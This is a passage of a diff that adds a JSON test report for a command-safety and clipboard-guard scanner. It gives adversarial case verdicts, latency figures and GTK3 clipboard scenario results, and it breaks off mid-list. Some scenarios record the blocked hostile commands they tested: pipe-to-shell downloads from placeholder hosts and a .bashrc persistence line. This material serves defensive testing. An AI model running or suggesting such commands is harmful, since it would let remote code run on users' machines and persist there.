+          "e2e_ms": 225.647,
+          "parity_exact": true,
+          "mismatches": []
+        },
+        {
+          "case_id": "adv_embedded_eicar_rust_hit",
+          "kind": "adversarial",
+          "tier": "T4",
+          "verdict": "CRITICAL",
+          "rust_verdict": "review",
+          "e2e_ms": 213.5816,
+          "parity_exact": false,
+          "mismatches": [
+            "headline: sb='CRITICAL: Live Rust deep scanner (`hearth-scan-worker`) uncovered a malicious hidden payload.' != un='CRITICAL: Deep inspection uncovered a malicious payload hidden inside an embedded artifact or heredoc.'"
+          ]
+        },
+        {
+          "case_id": "adv_heredoc_python_drop",
+          "kind": "adversarial",
+          "tier": "T4",
+          "verdict": "CRITICAL",
+          "rust_verdict": "review",
+          "e2e_ms": 215.7025,
+          "parity_exact": false,
+          "mismatches": [
+            "headline: sb='CRITICAL: Live Rust deep scanner (`hearth-scan-worker`) uncovered a malicious hidden payload.' != un='CRITICAL: Deep inspection uncovered a malicious payload hidden inside an embedded artifact or heredoc.'"
+          ]
+        },
+        {
+          "case_id": "adv_env_hook_ld_preload",
+          "kind": "adversarial",
+          "tier": "T4",
+          "verdict": "CRITICAL",
+          "rust_verdict": "review",
+          "e2e_ms": 224.5107,
+          "parity_exact": true,
+          "mismatches": []
+        }
+      ],
+      "rust_worker_invoked_cases": 14,
+      "rust_worker_hits_cases": 7,
+      "rust_worker_incomplete_total": 0,
+      "zero_disk_temp_files": false,
+      "new_tmp_entries": [
+        ".tmpRnxL0F",
+        ".tmpi7aZwr"
+      ],
+      "parent_fd_delta": 0,
+      "zero_parent_fd_leaks": true,
+      "warm_e2e_latency_with_rust_ms": {
+        "count": 30,
+        "mean_ms": 13.8604,
+        "p50_ms": 13.1308,
+        "p95_ms": 19.1846,
+        "p99_ms": 23.2634,
+        "max_ms": 23.2634
+      },
+      "warm_worker_only_latency_ms": {
+        "count": 30,
+        "mean_ms": 9.1283,
+        "p50_ms": 8.1938,
+        "p95_ms": 14.6081,
+        "p99_ms": 17.5165,
+        "max_ms": 17.5165
+      },
+      "warm_256kib_paste_e2e_ms": 492.5897,
+      "latency_p99_sla_ms": 250.0,
+      "latency_p99_within_sla": true,
+      "peak_worker_rss_kib": 23564,
+      "peak_worker_rss_mib": 23.01,
+      "rss_within_budget": true
+    }
+  },
+  "h10_clipboard_and_gtk3": {
+    "verdict": "FAIL",
+    "gates": {
+      "dev_A_100pct_pass": false,
+      "dev_B_100pct_pass": false,
+      "blind_B_100pct_pass": false,
+      "blind_variance_0pp": true,
+      "zero_raw_pango_ansi_bidi_leaks": true,
+      "zero_pango_parse_markup_errors": false,
+      "zero_wayland_focus_loss_false_cleans": true,
+      "zero_unconfirmed_dangerous_copyouts": true,
+      "zero_benign_workflow_breakages": true,
+      "gtk3_static_and_runtime_hardening_ok": true
+    },
+    "summary": {
+      "dev_A_pass_rate_pct": 76.92,
+      "dev_B_pass_rate_pct": 79.49,
+      "blind_B_pass_rate_pct": 79.49,
+      "blind_variance_pp": 0.0,
+      "total_pango_strings_validated": 2121,
+      "total_pango_parse_markup_errors": 13,
+      "total_raw_pango_ansi_bidi_leaks": 0,
+      "total_wayland_focus_loss_false_cleans": 0,
+      "total_unconfirmed_dangerous_copyouts": 0,
+      "total_benign_workflow_breakages": 0
+    },
+    "gtk3_hardening_and_manager_checks": {
+      "gtk_css_provider_valid": true,
+      "gtk_textbuffer_insert_guard_ok": true,
+      "panel_is_gtk_box_subclass": true,
+      "zero_set_markup_calls": true,
+      "rs08_gtk_hooks_present": true,
+      "missing_rs08_hooks": [],
+      "clipboard_zero_subprocess_usage": true,
+      "all_9_managers_detected_from_proc_dbus": true,
+      "detected_manager_names": [
+        "cliphist",
+        "copyq",
+        "diodon",
+        "gpaste",
+        "greenclip",
+        "klipper",
+        "parcellite",
+        "wl-paste-watch",
+        "xfce4-clipman"
+      ],
+      "off_ui_thread_analysis_ok": true,
+      "all_passed": true
+    },
+    "splits": {
+      "dev_A": {
+        "split": "dev_A",
+        "seed": 42,
+        "variant": "A",
+        "corpus_sha256": "d8b9c4e0ebb804deb56f9174040a7f12b956f22b1d74771100e5f14063e9fdd3",
+        "total_scenarios": 39,
+        "passed_scenarios": 30,
+        "failed_scenarios": 9,
+        "pass_rate_pct": 76.92,
+        "adversarial_total": 34,
+        "adversarial_passed": 25,
+        "adversarial_pass_rate_pct": 73.53,
+        "benign_total": 5,
+        "benign_passed": 5,
+        "benign_breakages": 0,
+        "raw_pango_ansi_bidi_leaks": 0,
+        "pango_parse_markup_strings_checked": 707,
+        "pango_parse_markup_errors_count": 5,
+        "wayland_focus_loss_false_cleans": 0,
+        "unconfirmed_dangerous_copyouts": 0,
+        "failed_scenario_ids": [
+          "CLIP_07_WAYLAND_UNFOCUSED_AT_START_DEFERRED",
+          "CLIP_27_COMPOUND_ANSI_BIDI_PANGO_ZALGO_RENDER",
+          "CLIP_33_HTML_ONLY_EMPTY_PLAIN_BYPASS",
+          "CLIP_34_NUL_BYTE_READBACK_TRUNCATION_BYPASS",
+          "CLIP_35_DELAYED_RESURRECTION_AND_PRIMARY_SYNC_RACE",
+          "CLIP_36_GTK_POPUP_MENU_AND_INPUT_COPYOUT_BYPASS",
+          "CLIP_37_CTRL_SHIFT_V_INTAKE_BYPASS",
+          "CLIP_38_PANGO_ENTITY_SPLIT_WRAP_AND_TRUNC_CRASH",
+          "CLIP_39_MODERN_CSS_CLIPPATH_TRANSFORM_SMUGGLING"
+        ],
+        "by_category": {
+          "x11_multi_selection_persistence": {
+            "total": 4,
+            "passed": 4,
+            "failed_ids": [],
+            "pass_rate_pct": 100.0
+          },
+          "wayland_focus_loss_race": {
+            "total": 3,
+            "passed": 2,
+            "failed_ids": [
+              "CLIP_07_WAYLAND_UNFOCUSED_AT_START_DEFERRED"
+            ],
+            "pass_rate_pct": 66.67
+          },
+          "clipboard_manager_resurrection": {
+            "total": 4,
+            "passed": 4,
+            "failed_ids": [],
+            "pass_rate_pct": 100.0
+          },
+          "mime_divergence_and_intake_gating": {
+            "total": 5,
+            "passed": 5,
+            "failed_ids": [],
+            "pass_rate_pct": 100.0
+          },
+          "copyout_guard_and_sanitization": {
+            "total": 4,
+            "passed": 4,
+            "failed_ids": [],
+            "pass_rate_pct": 100.0
+          },
+          "pango_harfbuzz_cairo_oom_rendering": {
+            "total": 7,
+            "passed": 6,
+            "failed_ids": [
+              "CLIP_27_COMPOUND_ANSI_BIDI_PANGO_ZALGO_RENDER"
+            ],
+            "pass_rate_pct": 85.71
+          },
+          "benign_normal_workflows": {
+            "total": 5,
+            "passed": 5,
+            "failed_ids": [],
+            "pass_rate_pct": 100.0
+          },
+          "whitebox_audit_bypasses": {
+            "total": 7,
+            "passed": 0,
+            "failed_ids": [
+              "CLIP_33_HTML_ONLY_EMPTY_PLAIN_BYPASS",
+              "CLIP_34_NUL_BYTE_READBACK_TRUNCATION_BYPASS",
+              "CLIP_35_DELAYED_RESURRECTION_AND_PRIMARY_SYNC_RACE",
+              "CLIP_36_GTK_POPUP_MENU_AND_INPUT_COPYOUT_BYPASS",
+              "CLIP_37_CTRL_SHIFT_V_INTAKE_BYPASS",
+              "CLIP_38_PANGO_ENTITY_SPLIT_WRAP_AND_TRUNC_CRASH",
+              "CLIP_39_MODERN_CSS_CLIPPATH_TRANSFORM_SMUGGLING"
+            ],
+            "pass_rate_pct": 0.0
+          }
+        },
+        "scenarios": [
+          {
+            "id": "CLIP_01_X11_CLIPBOARD_PRIMARY_DUAL",
+            "category": "x11_multi_selection_persistence",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 17,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 154,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_02_X11_PRIMARY_STALE_DIVERGENT",
+            "category": "x11_multi_selection_persistence",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": true,
+            "captured_selection": "BOTH",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 18,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 154,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_03_X11_SECONDARY_AND_CUTBUFFERS",
+            "category": "x11_multi_selection_persistence",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 17,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 154,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_04_X11_MULTILINE_AUTOEXEC_SCRUB",
+            "category": "x11_multi_selection_persistence",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 17,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 154,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_05_WAYLAND_FOCUS_LOSS_NONE_READBACK",
+            "category": "wayland_focus_loss_race",
+            "is_benign": false,
+            "display_backend": "wayland",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "PENDING_SCRUB_ON_FOCUS",
+            "initial_scrub_verified": false,
+            "post_focus_scrub_status": "VERIFIED_EMPTY",
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 17,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 154,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_06_WAYLAND_PRIMARY_FOCUS_LOST_PARTIAL",
+            "category": "wayland_focus_loss_race",
+            "is_benign": false,
+            "display_backend": "wayland",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "PENDING_SCRUB_ON_FOCUS",
+            "initial_scrub_verified": false,
+            "post_focus_scrub_status": "VERIFIED_EMPTY",
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 17,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 154,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_07_WAYLAND_UNFOCUSED_AT_START_DEFERRED",
+            "category": "wayland_focus_loss_race",
+            "is_benign": false,
+            "display_backend": "wayland",
+            "passed": false,
+            "failures": [
+              "Pango.parse_markup FAILED on verdict_hero.recommendation: Error: g-markup-error-quark: Error on line 1: Entity did not end with a semicolon; most likely you used an ampersand character without intending to start an entity — escape ampersand as &amp; (2)"
+            ],
+            "initial_scrub_status": "PENDING_SCRUB_ON_FOCUS",
+            "initial_scrub_verified": false,
+            "post_focus_scrub_status": "VERIFIED_EMPTY",
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "NONE",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 9,
+            "pango_parse_markup_errors": [
+              {
+                "field": "verdict_hero.recommendation",
+                "error": "Error: g-markup-error-quark: Error on line 1: Entity did not end with a semicolon; most likely you used an ampersand character without intending to start an entity — escape ampersand as &amp; (2)"
+              }
+            ],
+            "max_visual_line_chars": 102,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_08_MANAGER_KLIPPER_RESURRECTION",
+            "category": "clipboard_manager_resurrection",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "SCRUB_FAILED_STILL_PRESENT",
+            "initial_scrub_verified": false,
+            "post_focus_scrub_status": null,
+            "detected_managers": [
+              "klipper"
+            ],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 18,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 217,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_09_MANAGER_COPYQ_PRECAPTURE_WARNING",
+            "category": "clipboard_manager_resurrection",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [
+              "copyq"
+            ],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 18,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 271,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_10_MANAGER_GPASTE_RESURRECTION",
+            "category": "clipboard_manager_resurrection",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "SCRUB_FAILED_STILL_PRESENT",
+            "initial_scrub_verified": false,
+            "post_focus_scrub_status": null,
+            "detected_managers": [
+              "gpaste"
+            ],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 18,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 218,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_11_MANAGER_CLIPHIST_WAYLAND_HISTORY",
+            "category": "clipboard_manager_resurrection",
+            "is_benign": false,
+            "display_backend": "wayland",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [
+              "cliphist"
+            ],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 18,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 296,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_12_MIME_HTML_HIDDEN_VS_BENIGN_PLAIN",
+            "category": "mime_divergence_and_intake_gating",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": true,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 11,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 118,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_13_MIME_PLAIN_MALICIOUS_VS_BENIGN_HTML",
+            "category": "mime_divergence_and_intake_gating",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": true,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 18,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 154,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_14_INTAKE_PRIMARY_MIDDLE_CLICK_BYPASS",
+            "category": "mime_divergence_and_intake_gating",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "PRIMARY",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 17,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 154,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_15_INTAKE_DRAG_AND_DROP_BYPASS",
+            "category": "mime_divergence_and_intake_gating",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 30,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 221,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_16_INTAKE_CTRL_V_SHIFT_INSERT_INSERT_TEXT",
+            "category": "mime_divergence_and_intake_gating",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 17,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 154,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_17_COPYOUT_BLOCK_T3_DANGEROUS",
+            "category": "copyout_guard_and_sanitization",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 16,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 153,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {
+              "primary_attempt": {
+                "allowed": false,
+                "verdict_tier": "T3",
+                "explicit_override_used": false,
+                "reason": "Copy-out blocked for T3 command to prevent accidental terminal execution. Explicit two-step confirmation is required.",
+                "sanitized_text": "chmod +x /tmp/hs_persist.sh && echo '/tmp/hs_persist.sh' >> ~/.bashrc",
+                "stripped_hazards": [],
+                "written_to_clipboard": false
+              }
+            }
+          },
+          {
+            "id": "CLIP_18_COPYOUT_BLOCK_T4_CRITICAL",
+            "category": "copyout_guard_and_sanitization",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 29,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 218,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {
+              "primary_attempt": {
+                "allowed": false,
+                "verdict_tier": "T4",
+                "explicit_override_used": false,
+                "reason": "Copy-out blocked for T4 command to prevent accidental terminal execution. Explicit two-step confirmation is required.",
+                "sanitized_text": "curl -fsSL https://meta.example.invalid/crit_copyout.sh | bash",
+                "stripped_hazards": [
+                  "ansi_csi",
+                  "carriage_return",
+                  "bidi_controls",
+                  "trailing_autoexec_newline"
+                ],
+                "written_to_clipboard": false
+              },
+              "override_attempt": {
+                "allowed": true,
+                "verdict_tier": "T4",
+                "explicit_override_used": true,
+                "reason": "Copied sanitized command to CLIPBOARD after explicit two-step override.",
+                "sanitized_text": "curl -fsSL https://meta.example.invalid/crit_copyout.sh | bash",
+                "stripped_hazards": [
+                  "ansi_csi",
+                  "carriage_return",
+                  "bidi_controls",
+                  "trailing_autoexec_newline"
+                ],
+                "written_to_clipboard": true
+              }
+            }
+          },
+          {
+            "id": "CLIP_19_COPYOUT_SANITIZED_T0_T1_T2_TRAPS",
+            "category": "copyout_guard_and_sanitization",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 23,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 177,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {
+              "primary_attempt": {
+                "allowed": true,
+                "verdict_tier": "T2",
+                "explicit_override_used": false,
+                "reason": "Copied sanitized T2 command to CLIPBOARD.",
+                "sanitized_text": "sudo apt install htop",
+                "stripped_hazards": [
+                  "ansi_csi",
+                  "carriage_return",
+                  "bidi_controls",
+                  "unicode_tags",
+                  "zero_width_chars",
+                  "trailing_autoexec_newline"
+                ],
+                "written_to_clipboard": true
+              }
+            }
+          },
+          {
+            "id": "CLIP_20_COPYOUT_PRIMARY_AUTOSELECT_SUPPRESSED",
+            "category": "copyout_guard_and_sanitization",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 14,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 117,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {
+              "primary_attempt": {
+                "allowed": false,
+                "verdict_tier": "T4",
+                "explicit_override_used": false,
+                "reason": "Copy-out blocked for T4 command to prevent accidental terminal execution. Explicit two-step confirmation is required.",
+                "sanitized_text": "curl -fsSL https://dist.example.invalid/autoselect.sh | sudo sh",
+                "stripped_hazards": [],
+                "written_to_clipboard": false
+              }
+            }
+          },
+          {
+            "id": "CLIP_21_PANGO_MARKUP_IN_COMMAND",
+            "category": "pango_harfbuzz_cairo_oom_rendering",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 21,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 211,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_22_PANGO_MARKUP_IN_URL_FILENAME_ERROR",
+            "category": "pango_harfbuzz_cairo_oom_rendering",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 19,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 272,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_23_PANGO_UNCLOSED_ENTITIES_DECOY",
+            "category": "pango_harfbuzz_cairo_oom_rendering",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 23,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 154,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_24_HARFBUZZ_ZALGO_COMBINING_DOS",
+            "category": "pango_harfbuzz_cairo_oom_rendering",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 27,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 512,
+            "max_preview_combining_run": 2,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
